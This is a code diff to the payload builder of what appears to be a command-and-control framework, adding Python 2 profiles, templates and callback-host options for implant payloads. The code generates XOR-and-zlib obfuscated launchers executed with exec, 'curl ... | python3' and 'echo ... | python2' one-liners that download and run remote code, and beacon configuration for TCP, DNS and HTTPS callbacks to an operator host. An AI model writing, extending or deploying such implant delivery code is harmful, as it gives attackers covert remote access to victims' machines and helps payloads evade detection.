@@ -20,6 +20,8 @@ from .config_runtime import RUNTIME_CONFIG_SOURCE
 from .implant_transports import get_transport_source
 from .onboarding_transports import get_onboarding_transport_source
 from .onetime_bootstrap import ONETIME_BOOTSTRAP_SOURCE
+from .payload_target import PayloadTargetError, parse_callback_target, validate_public_url
+from .payload_templates import PayloadTemplateError, PayloadTemplateManager
 from .tls_manager import cert_fingerprint, cert_public_key_pin
 
 PAYLOAD_TOKEN_RE = re.compile(r"^[A-Za-z0-9_-]{16,128}$")
@@ -50,6 +52,17 @@ class PayloadBuilder:
         self.runtime = runtime
         self.store = runtime.store
         self.pipeline: CodeDeliveryPipeline = runtime.pipeline
+        self.templates = getattr(runtime, "payload_templates", None) or PayloadTemplateManager(runtime)
+
+    @staticmethod
+    def _interpreter_for_profile(profile: str) -> str:
+        return "python2" if str(profile or "") == "py2" else "python3"
+
+    def _resolve_template(self, template_id: str | None = None) -> dict:
+        try:
+            return self.templates.resolve(template_id or self.templates.default_id())
+        except PayloadTemplateError as exc:
+            raise PayloadError(str(exc)) from exc
 
     def _template(self, protocol: str) -> str:
         root = Path(__file__).resolve().parent
@@ -82,11 +95,21 @@ class PayloadBuilder:
         b64 = base64.b64encode(compressed).decode()
         return 'import base64,zlib;exec(zlib.decompress(base64.b64decode("' + b64 + '")))'
 
-    def _obfuscated_launcher(self, source: str) -> str:
+    def _obfuscated_launcher(self, source: str, profile: str = "py3_modern") -> str:
         compressed = zlib.compress(source.encode("utf-8"), 9)
         key = secrets.token_bytes(32)
         encoded = base64.b64encode(bytes(value ^ key[index % len(key)] for index, value in enumerate(compressed))).decode()
         key_hex = key.hex()
+        if str(profile or "") == "py2":
+            # Python 2 syntax: bytearray + exec statement, double quotes only so
+            # the launcher remains safe inside echo '...'.
+            return (
+                "import base64,binascii,zlib;"
+                f'_d=bytearray(base64.b64decode("{encoded}"));'
+                f'_k=bytearray(binascii.unhexlify("{key_hex}"));'
+                '_s="".join(chr(_d[_i]^_k[_i%len(_k)]) for _i in range(len(_d)));'
+                'exec zlib.decompress(_s)'
+            )
         a, b, c, d, i = (self._random_name() for _ in range(5))
         # Keep all string literals double-quoted so the resulting launcher can be
         # embedded safely inside the original single-quoted echo delivery method.
@@ -114,8 +137,9 @@ class PayloadBuilder:
                 return ""
         return ""
 
-    def _curl_command(self, url: str, ca_pem: str = "", expected_sha256: str = "") -> str:
+    def _curl_command(self, url: str, ca_pem: str = "", expected_sha256: str = "", python_bin: str = "python3") -> str:
         target = str(url or "")
+        pybin = str(python_bin or "python3")
         if target.lower().startswith("https://"):
             pin = ""
             if ca_pem:
@@ -129,47 +153,50 @@ class PayloadBuilder:
                 # Self-signed/local HTTPS: keep this delivery method as a real
                 # curl command. -k skips CA chain lookup while --pinnedpubkey
                 # still verifies the exact server public key.
-                return f'curl -k -fsSL --pinnedpubkey "sha256//{pin}" "{target}" | python3'
+                return f'curl -k -fsSL --pinnedpubkey "sha256//{pin}" "{target}" | {pybin}'
             if ca_pem:
-                return f'curl -k -fsSL "{target}" | python3'
-        return f'curl -fsSL "{target}" | python3'
+                return f'curl -k -fsSL "{target}" | {pybin}'
+        return f'curl -fsSL "{target}" | {pybin}'
 
-    def _base_methods(self, normal_launcher: str, download_url: str, launcher_hash: str = "", ca_pem: str = "") -> dict:
+    def _base_methods(self, normal_launcher: str, download_url: str, launcher_hash: str = "", ca_pem: str = "", profile: str = "py3_modern") -> dict:
         ca = ca_pem or self._download_ca_pem(download_url)
+        pybin = self._interpreter_for_profile(profile)
         return {
             # Direct echo stays first: it is the most portable delivery method.
-            "direct_echo": "echo '" + normal_launcher + "' | python3",
-            "short_downloader": self._short_loader(download_url, obfuscated=False, ca_pem=ca),
-            "curl": self._curl_command(download_url, ca_pem=ca),
+            "direct_echo": "echo '" + normal_launcher + "' | " + pybin,
+            "short_downloader": self._short_loader(download_url, obfuscated=False, ca_pem=ca, profile=profile),
+            "curl": self._curl_command(download_url, ca_pem=ca, python_bin=pybin),
         }
 
     def _method_command(self, record: dict, method: str, enabled: bool) -> str:
         source = str(record.get("_source") or "")
+        profile = str(record.get("python_profile") or "py3_modern")
+        pybin = self._interpreter_for_profile(profile)
         normal_launcher = str(record.get("_normal_launcher") or self._normal_launcher(source))
         download_url = str(record.get("download_url") or "")
         if method == "direct_echo":
             if enabled:
                 launcher = str(record.get("_direct_echo_launcher") or "")
                 if not launcher:
-                    launcher = self._obfuscated_launcher(source)
+                    launcher = self._obfuscated_launcher(source, profile=profile)
                     record["_direct_echo_launcher"] = launcher
             else:
                 launcher = normal_launcher
-            return "echo '" + launcher + "' | python3"
+            return "echo '" + launcher + "' | " + pybin
         if method == "short_downloader":
             if enabled:
                 if not record.get("_obfuscated_launcher"):
-                    record["_obfuscated_launcher"] = self._obfuscated_launcher(source)
+                    record["_obfuscated_launcher"] = self._obfuscated_launcher(source, profile=profile)
                 url = self._with_variant(download_url, "obfuscated")
-                return self._short_loader(url, obfuscated=True, ca_pem=self._download_ca_pem(url))
-            return self._short_loader(download_url, obfuscated=False, ca_pem=self._download_ca_pem(download_url))
+                return self._short_loader(url, obfuscated=True, ca_pem=self._download_ca_pem(url), profile=profile)
+            return self._short_loader(download_url, obfuscated=False, ca_pem=self._download_ca_pem(download_url), profile=profile)
         if method == "curl":
             if enabled:
                 if not record.get("_obfuscated_launcher"):
-                    record["_obfuscated_launcher"] = self._obfuscated_launcher(source)
+                    record["_obfuscated_launcher"] = self._obfuscated_launcher(source, profile=profile)
                 variant_url = self._with_variant(download_url, "obfuscated")
-                return self._curl_command(variant_url, ca_pem=self._download_ca_pem(variant_url))
-            return self._curl_command(download_url, ca_pem=self._download_ca_pem(download_url))
+                return self._curl_command(variant_url, ca_pem=self._download_ca_pem(variant_url), python_bin=pybin)
+            return self._curl_command(download_url, ca_pem=self._download_ca_pem(download_url), python_bin=pybin)
         raise PayloadError(f"unsupported delivery method: {method}")
 
     def generate(
@@ -178,6 +205,10 @@ class PayloadBuilder:
         name: str = "阶段二载荷",
         public_url: str | None = None,
         public_host_override: str | None = None,
+        public_port_override: int | str | None = None,
+        protocol_override: str | None = None,
+        callback_path: str | None = None,
+        template_id: str | None = None,
         fast_interval: float = 5.0,
         slow_interval: float = 30.0,
         finish_delay: float = 5.0,
@@ -204,30 +235,40 @@ class PayloadBuilder:
             while token in self.runtime.active_payloads:
                 token = secrets.token_urlsafe(24)
         beacon_id = beacon_id or new_id("beacon_")
+        template = self._resolve_template(template_id)
+        profile = str(template.get("profile") or "py3_modern")
         bind_host = str(listener.get("host") or "")
         public_host = str(listener.get("public_host") or bind_host)
-        override_host = str(public_host_override or "").strip()
+        listener_port = int(listener.get("port") or 0)
+        listener_protocol = str(listener.get("protocol") or "tcp").lower()
+        try:
+            callback = parse_callback_target(
+                str(public_host_override or ""),
+                public_port_override,
+                default_protocol=str(protocol_override or listener_protocol),
+                default_port=listener_port,
+            )
+        except PayloadTargetError as exc:
+            raise PayloadError(str(exc)) from exc
+        override_host = str(callback.get("host") or "")
+        protocol = str(callback.get("protocol") or listener_protocol).lower()
         if override_host:
-            if not re.fullmatch(r"[A-Za-z0-9._:\[\]-]{1,253}", override_host):
-                raise PayloadError("public_host must be an IP address or domain name")
             public_host = override_host
-        public_base = (public_url or self.runtime.data_plane.base_url).rstrip("/")
-        parsed_public = urllib.parse.urlsplit(public_base)
-        if (
-            parsed_public.scheme not in {"http", "https"}
-            or not parsed_public.hostname
-            or not re.fullmatch(r"https?://[A-Za-z0-9._:\[\]-]+(?::[0-9]{1,5})?(?:/[A-Za-z0-9._~%/-]*)?", public_base)
-        ):
-            raise PayloadError("public_url must be a safe http/https URL")
+        port = int(callback.get("port") or listener_port or 0)
+        callback_path = str(callback.get("path") or callback_path or "")
+        if callback_path and protocol not in {"http", "https"}:
+            raise PayloadError("callback URL paths are only supported for http/https protocols")
+        try:
+            public_base = validate_public_url(public_url or self.runtime.data_plane.base_url)
+        except PayloadTargetError as exc:
+            raise PayloadError(str(exc)) from exc
         dh_private = secrets.randbelow(_DH_PRIME - 3) + 2
         dh_server_public = pow(_DH_GENERATOR, dh_private, _DH_PRIME)
-        port = int(listener["port"])
-        protocol = listener["protocol"]
         listener_options = listener.get("options") or {}
         dns_domain = str(listener_options.get("dns_domain") or listener.get("dns_domain") or "")
         dns_resolver = str(listener_options.get("dns_resolver") or "")
         dns_resolver_port = int(listener_options.get("dns_resolver_port") or 53)
-        if override_host and str(protocol).lower() == "dns" and not re.fullmatch(r"[0-9.]+", override_host):
+        if override_host and protocol == "dns" and not re.fullmatch(r"[0-9.]+", override_host):
             dns_domain = override_host
         fast_interval = max(1.0, min(float(fast_interval), 600.0))
         slow_interval = max(fast_interval, min(float(slow_interval), 3600.0))
@@ -275,7 +316,13 @@ class PayloadBuilder:
             "dns_domain": dns_domain,
             "dns_resolver": dns_resolver,
             "dns_resolver_port": dns_resolver_port,
+            "python_template_id": str(template.get("id") or ""),
+            "python_profile": profile,
+            "python_template_name": str(template.get("name") or ""),
+            "callback_target": str(callback.get("target") or (f"{public_host}:{port}" if public_host and port else "")),
         }
+        if callback_path:
+            config["http_path"] = callback_path
         if protocol == "https":
             config_dir = self.runtime.settings.config_dir
             ca_path = config_dir / "ca.crt"
@@ -291,7 +338,10 @@ class PayloadBuilder:
         config_key = new_config_key()
         config_blob = pack_config(config, config_key, b"cfg-v1")
         config_init = packed_init(config_blob, split_key(config_key), b"cfg-v1")
-        source = self._template(protocol).replace("CONFIG = __CONFIG_JSON__", config_init)
+        try:
+            source = self.templates.compose_stage2(template, protocol, config_init)
+        except PayloadTemplateError as exc:
+            raise PayloadError(str(exc)) from exc
         prepared = self.pipeline.prepare(source, "payload", ref=payload_id, filename=f"<payload:{payload_id}>")
         source = prepared.source
         download_url = f"{public_base}/p/{token}"
@@ -299,7 +349,7 @@ class PayloadBuilder:
         # not the raw implant source. Transport traffic remains AEAD-sealed.
         launcher = self._normal_launcher(source)
         launcher_hash = hashlib.sha256(launcher.encode("utf-8")).hexdigest()
-        methods = self._base_methods(launcher, download_url, launcher_hash=launcher_hash)
+        methods = self._base_methods(launcher, download_url, launcher_hash=launcher_hash, profile=profile)
         record = {
             "id": payload_id,
             "name": name,
@@ -341,7 +391,13 @@ class PayloadBuilder:
             "dns_domain": dns_domain,
             "dns_resolver": dns_resolver,
             "dns_resolver_port": dns_resolver_port,
+            "python_template_id": str(template.get("id") or ""),
+            "python_template_name": str(template.get("name") or ""),
+            "python_profile": profile,
+            "callback_target": str(callback.get("target") or (f"{public_host}:{port}" if public_host and port else "")),
         }
+        if callback_path:
+            record["http_path"] = callback_path
         # Payload workshop is intentionally transient: the active payload is
         # kept in memory only and no payload history is written to disk.
         record["_source"] = source
@@ -354,7 +410,14 @@ class PayloadBuilder:
         # history list. It is stored outside the data directory and is never
         # exposed by the payload workshop.
         self._persist_active_payload(token, record, launcher)
-        self.store.event("payload.created", {"payload_id": payload_id, "listener_id": listener_id, "beacon_id": beacon_id, "protocol": protocol})
+        self.store.event("payload.created", {
+            "payload_id": payload_id,
+            "listener_id": listener_id,
+            "beacon_id": beacon_id,
+            "protocol": protocol,
+            "python_template_id": str(template.get("id") or ""),
+            "python_profile": profile,
+        })
         return self.public(record)
 
     def regenerate(self, record: dict, new_token: str | None = None) -> dict:
@@ -367,9 +430,13 @@ class PayloadBuilder:
             raise PayloadError("payload token must be 16..128 URL-safe characters")
         while token in self.runtime.active_payloads and token != str(record.get("token") or ""):
             token = secrets.token_urlsafe(24)
+        template = self._resolve_template(record.get("python_template_id"))
+        profile = str(template.get("profile") or "py3_modern")
         protocol = str(record.get("protocol") or "tcp").lower()
         public_host = str(record.get("host") or "")
         port = int(record.get("port") or 0)
+        callback_target = str(record.get("callback_target") or (f"{public_host}:{port}" if public_host and port else ""))
+        http_path = str(record.get("http_path") or "")
         settings = dict(record.get("settings") or {})
         fast_interval = float(settings.get("fast_interval", 5.0))
         slow_interval = float(settings.get("slow_interval", 600.0))
@@ -404,7 +471,13 @@ class PayloadBuilder:
             "dns_domain": str(record.get("dns_domain") or ""),
             "dns_resolver": str(record.get("dns_resolver") or ""),
             "dns_resolver_port": int(record.get("dns_resolver_port") or 53),
+            "python_template_id": str(template.get("id") or ""),
+            "python_profile": profile,
+            "python_template_name": str(template.get("name") or ""),
+            "callback_target": callback_target,
         }
+        if http_path:
+            config["http_path"] = http_path
         if protocol == "https":
             config_dir = self.runtime.settings.config_dir
             ca_path = config_dir / "ca.crt"
@@ -420,7 +493,10 @@ class PayloadBuilder:
         config_key = new_config_key()
         config_blob = pack_config(config, config_key, b"cfg-v1")
         config_init = packed_init(config_blob, split_key(config_key), b"cfg-v1")
-        source = self._template(protocol).replace("CONFIG = __CONFIG_JSON__", config_init)
+        try:
+            source = self.templates.compose_stage2(template, protocol, config_init)
+        except PayloadTemplateError as exc:
+            raise PayloadError(str(exc)) from exc
         prepared = self.pipeline.prepare(source, "payload", ref=payload_id, filename=f"<payload:{payload_id}>")
         source = prepared.source
         old_download = str(record.get("download_url") or "")
@@ -433,7 +509,7 @@ class PayloadBuilder:
         download_url = f"{public_base}/p/{token}"
         launcher = self._normal_launcher(source)
         launcher_hash = hashlib.sha256(launcher.encode("utf-8")).hexdigest()
-        methods = self._base_methods(launcher, download_url, launcher_hash=launcher_hash)
+        methods = self._base_methods(launcher, download_url, launcher_hash=launcher_hash, profile=profile)
         updated = dict(record)
         updated.update({
             "token": token,
@@ -457,6 +533,10 @@ class PayloadBuilder:
             "methods": methods,
             "obfuscated_download_url": self._with_variant(download_url, "obfuscated"),
             "settings": settings,
+            "python_template_id": str(template.get("id") or ""),
+            "python_template_name": str(template.get("name") or ""),
+            "python_profile": profile,
+            "callback_target": callback_target,
             "revoked": False,
             "_source": source,
             "_normal_launcher": launcher,
@@ -497,7 +577,13 @@ class PayloadBuilder:
             "dns_domain": str(record.get("dns_domain") or ""),
             "dns_resolver": str(record.get("dns_resolver") or ""),
             "dns_resolver_port": int(record.get("dns_resolver_port") or 53),
+            "python_template_id": str(record.get("python_template_id") or ""),
+            "python_profile": str(record.get("python_profile") or "py3_modern"),
+            "python_template_name": str(record.get("python_template_name") or ""),
+            "callback_target": str(record.get("callback_target") or ""),
         }
+        if record.get("http_path"):
+            config["http_path"] = str(record.get("http_path") or "")
         if protocol == "https":
             config_dir = self.runtime.settings.config_dir
             trust_path = config_dir / "ca.crt"
@@ -514,15 +600,15 @@ class PayloadBuilder:
         return config
 
     def _build_onetime_bootstrap(self, record: dict):
-        root = Path(__file__).resolve().parent
-        crypto_source = (root / "crypto.py").read_text(encoding="utf-8")
+        template = self._resolve_template(record.get("python_template_id"))
         config = self._onetime_transport_config(record)
         config_key = new_config_key()
         config_blob = pack_config(config, config_key, b"cfg-onetime")
         config_init = packed_init(config_blob, split_key(config_key), b"cfg-onetime")
-        body = ONETIME_BOOTSTRAP_SOURCE.replace("CONFIG = __ONETIME_CONFIG__", config_init)
-        body = body.replace("# __ONBOARD_TRANSPORT_CODE__", get_onboarding_transport_source(str(config.get("protocol", "tcp"))))
-        source = crypto_source + "\n\n" + RUNTIME_CONFIG_SOURCE + "\n\n" + body
+        try:
+            source = self.templates.compose_onetime(template, str(config.get("protocol", "tcp")), config_init)
+        except PayloadTemplateError as exc:
+            raise PayloadError(str(exc)) from exc
         prepared = self.pipeline.prepare(source, "payload", filename="<onetime-bootstrap>")
         return prepared, config
 
@@ -535,7 +621,8 @@ class PayloadBuilder:
         if not download_url:
             token = str(record.get("token") or "")
             download_url = f"{record.get('public_base') or self.runtime.data_plane.base_url}/p/{token}"
-        methods = self._base_methods(launcher, download_url, launcher_hash=launcher_hash)
+        profile = str(record.get("python_profile") or "py3_modern")
+        methods = self._base_methods(launcher, download_url, launcher_hash=launcher_hash, profile=profile)
         updated = dict(record)
         updated.update({
             "payload_type": "onetime",
@@ -567,6 +654,10 @@ class PayloadBuilder:
         name: str = "一次性载荷",
         public_url: str | None = None,
         public_host_override: str | None = None,
+        public_port_override: int | str | None = None,
+        protocol_override: str | None = None,
+        callback_path: str | None = None,
+        template_id: str | None = None,
         fast_interval: float = 5.0,
         slow_interval: float = 30.0,
         finish_delay: float = 5.0,
@@ -583,6 +674,10 @@ class PayloadBuilder:
             name=name,
             public_url=public_url,
             public_host_override=public_host_override,
+            public_port_override=public_port_override,
+            protocol_override=protocol_override,
+            callback_path=callback_path,
+            template_id=template_id,
             fast_interval=fast_interval,
             slow_interval=slow_interval,
             finish_delay=finish_delay,
@@ -609,6 +704,8 @@ class PayloadBuilder:
             "payload_id": wrapped.get("id"),
             "beacon_id": fixed_beacon_id,
             "listener_id": listener_id,
+            "python_template_id": wrapped.get("python_template_id", ""),
+            "python_profile": wrapped.get("python_profile", "py3_modern"),
         })
         return self.public(wrapped)
 
@@ -649,9 +746,14 @@ class PayloadBuilder:
         data_dir = getattr(getattr(self.runtime, "settings", None), "data_dir", None)
         write_encrypted_json(path, data_dir, {"record": record, "source": source})
 
-    def _short_loader(self, url: str, obfuscated: bool = False, expected_sha256: str = "", ca_pem: str = "") -> str:
+    def _short_loader(self, url: str, obfuscated: bool = False, expected_sha256: str = "", ca_pem: str = "", profile: str = "py3_modern") -> str:
         url_b64 = base64.b64encode(url.encode("utf-8")).decode("ascii")
         ca_b64 = base64.b64encode(ca_pem.encode("utf-8")).decode("ascii") if ca_pem else ""
+        if str(profile or "") == "py2":
+            # The download endpoint serves a launch script; Python 2 executes
+            # it through the exec statement (single parenthesized expression).
+            code = 'import urllib2,base64;exec urllib2.urlopen(base64.b64decode("' + url_b64 + '")).read()'
+            return "echo '" + code + "' | python2"
         if not obfuscated:
             if ca_b64:
                 code = (
